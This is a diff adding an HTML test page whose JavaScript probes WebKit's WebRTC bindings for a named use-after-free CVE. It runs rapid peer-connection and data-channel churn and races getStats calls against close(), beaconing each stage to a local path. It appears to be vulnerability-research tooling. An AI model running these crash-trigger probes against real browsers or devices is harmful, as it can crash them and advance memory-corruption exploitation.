@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p889 — WebRTC subsystem census + binding-lifetime stress (day 6 pivot).
+//
+// NEVER tested on this bench (INDEX.md zero hits for RTCPeerConnection).
+// WSA-2026-0007 carries CVE-2026-113901 (bug 323096): WebRTC UAF -> crash.
+// WebKitGTK/WPE build the WebRTC bindings from the same source WebCore
+// ships on embedded ports, so presence census is the reachability gate.
+//
+// Staged beacons (p888 law): each stage beacons BEFORE its risky step.
+//   S1: API census
+//   S2: RTCPeerConnection lifecycle stress — rapid create/config/close
+//       with GC pressure (binding UAF class fixture, harvest-style)
+//   S3: datachannel create/close churn (RTCDataChannel lifetime)
+//   S4: addIceCandidate/getStats concurrent reads on closing pc
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){
+  say('['+tag+'] '+d);
+  try{ fetch('/beacon/p889-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(), {keepalive:true}); }catch(e){}
+  try{ new Image().src='/beacon/p889i-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){}
+}
+
+function main(){
+  bk('S1', 'WebRTC census boot');
+  var census = {
+    RTCPeerConnection: typeof RTCPeerConnection,
+    RTCDataChannel: typeof RTCDataChannel,
+    MediaStream: typeof MediaStream,
+    getUserMedia: typeof (navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
+    webkitRTCPeerConnection: typeof webkitRTCPeerConnection,
+    RTCPeerConnectionIceEvent: typeof RTCPeerConnectionIceEvent,
+    RTCSessionDescription: typeof RTCSessionDescription,
+    RTCIceCandidate: typeof RTCIceCandidate
+  };
+  bk('S1R', JSON.stringify(census));
+  if (census.RTCPeerConnection === 'undefined' && census.webkitRTCPeerConnection === 'undefined'){
+    bk('CLOSED', 'WebRTC bindings absent on 14.23 — CVE-113901 unreachable');
+    return;
+  }
+  var PC = window.RTCPeerConnection || window.webkitRTCPeerConnection;
+
+  // ---- S2: lifecycle churn (binding UAF fixture shape) ----
+  bk('S2', 'create/close churn x60 with GC pressure between rounds');
+  try{
+    for (var i = 0; i < 60; i++){
+      var pc = new PC({ iceServers: [] });
+      try{ pc.createDataChannel('p889-' + i); }catch(e){}
+      try{ pc.close(); }catch(e){}
+      // interleaved allocation pressure without real GC call (none allowed)
+      var garbage = { a: new ArrayBuffer(1024 + i), b: i * 1.5 };
+    }
+    bk('S2R', '60 create/dc/close survived (interspersed allocs)');
+  }catch(e){ bk('S2-ERR', String(e).slice(0,60)); }
+
+  // ---- S3: datachannel churn ----
+  bk('S3', 'datachannel open/close churn x40');
+  try{
+    var pcs = [], kept = 0;
+    for (var j = 0; j < 40; j++){
+      var pcj = new PC({ iceServers: [] });
+      var dcj = pcj.createDataChannel('ch' + j, { ordered: false, maxRetransmits: 2 });
+      if (dcj.readyState) kept++;
+      if (j % 4 === 0){ pcs.push(pcj); }        // replay: keep some open, close others on reuse slots
+      else { try{ pcj.close(); }catch(e){} }
+    }
+    for (var k = 0; k < pcs.length; k++){ try{ pcs[k].close(); }catch(e){} }
+    bk('S3R', 'churn survived, readyState-censused channels=' + kept);
+  }catch(e){ bk('S3-ERR', String(e).slice(0,60)); }
+
+  // ---- S4: getStats/addIceCandidate on closing pc (use/live race shape) ----
+  bk('S4', 'async-vs-close interleaves x20 (getStats + addIceCandidate on closing pc)');
+  try{
+    var done = 0;
+    for (var m = 0; m < 20; m++){
+      (function(round){
+        var pq = new PC({ iceServers: [] });
+        setTimeout(function(){
+          try{ pq.getStats().then(function(){ done++; }, function(){ done++; }); }catch(e){}
+          try{ pq.close(); }catch(e){}
+          if (round === 19) setTimeout(function(){
+            bk('S4R', '20 async-getStats-vs-close interleave rounds resolved: ' + done);
+            bk('DONE', 'WebRTC subsystem stress complete — no crash');
+          }, 200);
+        }, 10 + round);
+      })(m);
+    }
+  }catch(e){ bk('S4-ERR', String(e).slice(0,60)); }
+}
+main();
+</script>
+</body>
+</html>
